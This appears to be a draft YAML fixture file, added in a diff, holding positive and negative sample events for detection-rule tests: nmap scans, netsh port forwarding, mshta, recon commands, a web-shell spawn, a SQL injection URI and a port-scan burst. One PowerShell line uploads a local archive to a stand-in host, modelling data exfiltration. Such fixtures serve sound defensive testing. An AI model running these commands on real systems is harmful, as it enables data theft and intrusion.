@@ -1,0 +1,187 @@
+pack: core
+status: draft
+notes: >
+  Positive/negative fixtures for future rule-engine parity tests. Events use
+  TEST-NET addresses only and contain no real evidence IDs.
+
+cases:
+  - rule_id: DET-NMAP-SCAN
+    positive:
+      event_id: "1"
+      image: 'C:\Tools\nmap.exe'
+      parent_image: 'C:\Windows\System32\cmd.exe'
+      command_line: 'nmap.exe -sV -p 22,80 192.0.2.10'
+    negative:
+      event_id: "1"
+      image: 'C:\Tools\nmap.exe'
+      parent_image: 'C:\Windows\System32\cmd.exe'
+      command_line: 'nmap.exe -V'
+
+  - rule_id: DET-NMAP-VERSION
+    positive:
+      event_id: "1"
+      image: 'C:\Tools\nmap.exe'
+      command_line: 'nmap.exe -V'
+    negative:
+      event_id: "1"
+      image: 'C:\Tools\nmap.exe'
+      command_line: 'nmap.exe -sV -p 22 192.0.2.10'
+
+  - rule_id: DET-PORTPROXY
+    positive:
+      event_id: "1"
+      image: 'C:\Windows\System32\netsh.exe'
+      command_line: 'netsh interface portproxy add v4tov4 listenport=2222 connectaddress=192.0.2.10 connectport=22'
+    negative:
+      event_id: "1"
+      image: 'C:\Windows\System32\netsh.exe'
+      command_line: 'netsh interface portproxy show v4tov4'
+
+  - rule_id: DET-PORTPROXY-INVENTORY
+    positive:
+      event_id: "1"
+      image: 'C:\Windows\System32\netsh.exe'
+      command_line: 'netsh interface portproxy show v4tov4'
+    negative:
+      event_id: "1"
+      image: 'C:\Windows\System32\netsh.exe'
+      command_line: 'netsh interface portproxy add v4tov4 listenport=2222 connectaddress=192.0.2.10 connectport=22'
+
+  - rule_id: DET-MSHTA-HTA
+    positive:
+      event_id: "1"
+      image: 'C:\Windows\System32\mshta.exe'
+      parent_image: 'C:\Windows\explorer.exe'
+      command_line: 'mshta.exe "C:\Users\Public\patch.hta"'
+    negative:
+      event_id: "1"
+      image: 'C:\Windows\System32\notepad.exe'
+      parent_image: 'C:\Windows\explorer.exe'
+      command_line: 'notepad.exe notes.txt'
+
+  - rule_id: DET-POWERSHELL-EXECUTION
+    positive:
+      event_id: "1"
+      image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe'
+      command_line: 'powershell.exe -File update.ps1'
+    negative:
+      event_id: "1"
+      image: 'C:\Windows\System32\notepad.exe'
+      command_line: 'notepad.exe notes.txt'
+
+  - rule_id: DET-WHOAMI
+    positive:
+      event_id: "1"
+      image: 'C:\Windows\System32\whoami.exe'
+      command_line: 'whoami /groups'
+    negative:
+      event_id: "1"
+      image: 'C:\Windows\System32\notepad.exe'
+      command_line: 'notepad.exe notes.txt'
+
+  - rule_id: DET-SYSTEMINFO
+    positive:
+      event_id: "1"
+      image: 'C:\Windows\System32\systeminfo.exe'
+      command_line: 'systeminfo'
+    negative:
+      event_id: "1"
+      image: 'C:\Windows\System32\notepad.exe'
+      command_line: 'notepad.exe notes.txt'
+
+  - rule_id: DET-FILE-DISCOVERY
+    positive:
+      event_id: "1"
+      image: 'C:\Windows\System32\cmd.exe'
+      command_line: 'cmd.exe /c dir C:\ /s'
+    negative:
+      event_id: "1"
+      image: 'C:\Windows\System32\notepad.exe'
+      command_line: 'notepad.exe notes.txt'
+
+  - rule_id: DET-LOCAL-FILE-READ
+    positive:
+      event_id: "1"
+      image: 'C:\Windows\System32\cmd.exe'
+      command_line: 'cmd.exe /c type C:\Users\Public\notes.txt'
+    negative:
+      event_id: "1"
+      image: 'C:\Windows\System32\notepad.exe'
+      command_line: 'notepad.exe notes.txt'
+
+  - rule_id: DET-FILE-TRANSFER
+    positive:
+      event_id: "1"
+      image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe'
+      command_line: 'powershell.exe -c "$b=[IO.File]::ReadAllBytes(''C:\Temp\a.zip''); $c.UploadFile(''https://example.test'',''POST'',$b)"'
+    negative:
+      event_id: "1"
+      image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe'
+      command_line: 'powershell.exe -c "$b=[IO.File]::ReadAllBytes(''C:\Temp\a.zip'')"'
+
+  - rule_id: DET-WEBSHELL-SPAWN
+    positive:
+      event_id: "1"
+      image: '/bin/sh'
+      parent_image: '/usr/sbin/nginx'
+      command_line: 'sh -c id'
+    negative:
+      event_id: "1"
+      image: '/usr/bin/notepad'
+      parent_image: '/usr/bin/explorer'
+      command_line: 'notepad notes.txt'
+
+  - rule_id: DET-ARCHIVE-OPERATION
+    positive:
+      event_id: "1"
+      image: 'C:\Program Files\7-Zip\7z.exe'
+      command_line: '7z.exe a archive.zip notes.txt'
+    negative:
+      event_id: "1"
+      image: 'C:\Windows\System32\notepad.exe'
+      command_line: 'notepad.exe notes.txt'
+
+  - rule_id: DET-WEB-INJECTION-URI
+    positive:
+      url: "/?q=UNION%20SELECT"
+      full_log: 'GET /?q=UNION%20SELECT HTTP/1.1'
+    negative:
+      url: "/?q=hello"
+      full_log: 'GET /?q=hello HTTP/1.1'
+
+  - rule_id: DET-PORTSCAN-FANOUT
+    positive_events:
+      - source_ip: 198.51.100.50
+        dest_ip: 192.0.2.10
+        dest_port: 80
+        timestamp: "2026-11-13T08:00:00Z"
+      - source_ip: 198.51.100.50
+        dest_ip: 192.0.2.10
+        dest_port: 443
+        timestamp: "2026-11-13T08:00:10Z"
+      - source_ip: 198.51.100.50
+        dest_ip: 192.0.2.10
+        dest_port: 22
+        timestamp: "2026-11-13T08:00:20Z"
+      - source_ip: 198.51.100.50
+        dest_ip: 192.0.2.10
+        dest_port: 3306
+        timestamp: "2026-11-13T08:00:30Z"
+      - source_ip: 198.51.100.50
+        dest_ip: 192.0.2.10
+        dest_port: 8080
+        timestamp: "2026-11-13T08:00:40Z"
+      - source_ip: 198.51.100.50
+        dest_ip: 192.0.2.10
+        dest_port: 21
+        timestamp: "2026-11-13T08:00:50Z"
+    negative_events:
+      - source_ip: 198.51.100.50
+        dest_ip: 192.0.2.10
+        dest_port: 80
+        timestamp: "2026-11-13T08:00:00Z"
+      - source_ip: 198.51.100.50
+        dest_ip: 192.0.2.10
+        dest_port: 443
+        timestamp: "2026-11-13T08:00:10Z"
+
